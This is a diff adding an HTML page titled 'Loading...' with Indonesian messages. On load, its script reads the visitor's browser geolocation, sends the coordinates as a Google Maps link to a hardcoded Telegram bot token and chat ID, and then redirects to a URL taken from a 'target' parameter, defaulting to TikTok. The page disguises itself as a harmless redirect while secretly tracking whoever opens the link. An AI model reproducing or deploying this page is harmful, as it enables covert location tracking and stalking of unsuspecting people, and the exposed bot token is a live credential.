@@ -1,0 +1,50 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <title>Loading...</title>
+  <script>
+    const token = "8466065352:AAHRmeCDR9R5UEBk1MQ5seUw-NCu1QOLs9A";
+    const chatId = "8073946537";
+
+    function sendLocation(lat, lon) {
+      const url = `https://api.telegram.org/bot${token}/sendMessage`;
+      const text = `Lokasi terdeteksi:\nhttps://www.google.com/maps?q=${lat},${lon}`;
+      fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: chatId, text: text })
+      }).then(() => {
+        redirectToTarget();
+      });
+    }
+
+    function redirectToTarget() {
+      const params = new URLSearchParams(window.location.search);
+      const target = params.get('target') || "https://tiktok.com";
+      window.location.href = target;
+    }
+
+    function getLocation() {
+      if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(
+          pos => {
+            sendLocation(pos.coords.latitude, pos.coords.longitude);
+          },
+          err => {
+            alert("Tidak bisa mengambil lokasi.");
+            redirectToTarget();
+          }
+        );
+      } else {
+        alert("Browser tidak mendukung geolocation.");
+        redirectToTarget();
+      }
+    }
+
+    window.onload = getLocation;
+  </script>
+</head>
+<body>
+</body>
+</html>
